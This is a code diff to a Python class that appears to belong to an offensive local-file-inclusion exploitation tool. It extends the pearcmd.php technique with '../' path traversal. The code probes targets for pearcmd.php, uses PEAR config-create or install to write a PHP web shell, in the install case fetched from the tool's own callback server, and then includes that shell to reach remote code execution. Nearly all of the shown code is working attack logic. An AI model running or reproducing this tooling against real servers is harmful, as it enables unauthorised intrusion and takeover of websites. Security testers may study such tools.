@@ -168,17 +168,34 @@ class PearcmdTechnique(BaseTechnique):
 
     def _find_pearcmd(self, parts, injection_index, http_method):
         """Try known pearcmd.php paths and return the first that
-        is actually executable (not just readable)."""
-        for path in self._get_pearcmd_paths():
-            self.logger.info(
-                f"testing pearcmd.php at '{path}'")
+        is actually executable (not just readable).
 
-            found = self._probe_pearcmd(
-                path, parts, injection_index, http_method)
-            if found == 'Q':
-                return 'Q'
-            if found:
-                return path
+        First tries all paths at depth 0 (absolute), then with
+        increasing ``../`` traversal (1 through ``config.move``)
+        to handle cases where the include has a non-controllable
+        prefix like ``include('xxx/' . $_GET['lang'])``.
+        """
+        paths = self._get_pearcmd_paths()
+        move = self.config.move
+        start_depth = self.config.found_move
+
+        for depth in range(start_depth, move + 1):
+            for path in paths:
+                if depth:
+                    probe_path = '../' * depth + path.lstrip('/')
+                else:
+                    probe_path = path
+                depth_info = f" (depth {depth})" if depth else ''
+                self.logger.info(
+                    f"testing pearcmd.php at '{probe_path}'{depth_info}")
+
+                found = self._probe_pearcmd(
+                    probe_path, parts, injection_index, http_method)
+                if found == 'Q':
+                    return 'Q'
+                if found:
+                    self._pearcmd_depth = depth
+                    return probe_path
 
         self.logger.info("pearcmd.php not found or not executable")
 
@@ -246,6 +263,9 @@ class PearcmdTechnique(BaseTechnique):
             "attempting pearcmd config-create exploitation "
             "(no outbound connection needed)")
 
+        depth = getattr(self, '_pearcmd_depth', 0)
+        traversal = '../' * depth if depth else ''
+
         for write_dir in self._get_config_create_dirs():
             shell_path = f'{write_dir}/{shell_name}'
             argv_part = f'+config-create+/{php_code_url}+{shell_path}'
@@ -268,8 +288,10 @@ class PearcmdTechnique(BaseTechnique):
                     f"config-create reported success for {shell_path}")
 
             # Verify by including the written file
+            include_path = (traversal + shell_path.lstrip('/')
+                            if traversal else shell_path)
             resp2, _ = self._inject_payload(
-                shell_path, injection_index, parts, http_method)
+                include_path, injection_index, parts, http_method)
 
             if resp2 == 'Q':
                 return 'Q'
@@ -284,8 +306,8 @@ class PearcmdTechnique(BaseTechnique):
                     http_method=http_method,
                     param_name=param_name,
                     technique_type='pearcmd (config-create)',
-                    payload=shell_path,
-                    move=0,
+                    payload=include_path,
+                    move=depth,
                     extra={
                         'pearcmd_path': pearcmd_path,
                         'shell_dir': write_dir,
@@ -320,7 +342,7 @@ class PearcmdTechnique(BaseTechnique):
         from lib.oob_server import start_oob_server
         server = start_oob_server(
             cfg, self.logger,
-            response_body=php_body, timeout=self.OOB_TIMEOUT)
+            response_body=php_body, timeout=cfg.callback_timeout)
         if not server:
             return None
 
@@ -373,8 +395,13 @@ class PearcmdTechnique(BaseTechnique):
             "the downloaded shell")
 
         # Include the downloaded file
+        depth = getattr(self, '_pearcmd_depth', 0)
+        traversal = '../' * depth if depth else ''
+
         for base in self.INSTALL_DOWNLOAD_BASES:
-            include_path = f'{base}/{shell_name}'
+            abs_path = f'{base}/{shell_name}'
+            include_path = (traversal + abs_path.lstrip('/')
+                            if traversal else abs_path)
             self.logger.debug(
                 f"trying to include '{include_path}'")
 
@@ -389,13 +416,13 @@ class PearcmdTechnique(BaseTechnique):
                     f"vulnerable to pearcmd.php install exploitation "
                     f"— remote code execution achieved via "
                     f"pear install + LFI inclusion! "
-                    f"(shell at {include_path})", bold=True)
+                    f"(shell at {abs_path})", bold=True)
                 return Finding(
                     http_method=http_method,
                     param_name=param_name,
                     technique_type='pearcmd (install)',
                     payload=include_path,
-                    move=0,
+                    move=depth,
                     extra={'pearcmd_path': pearcmd_path},
                 )
 
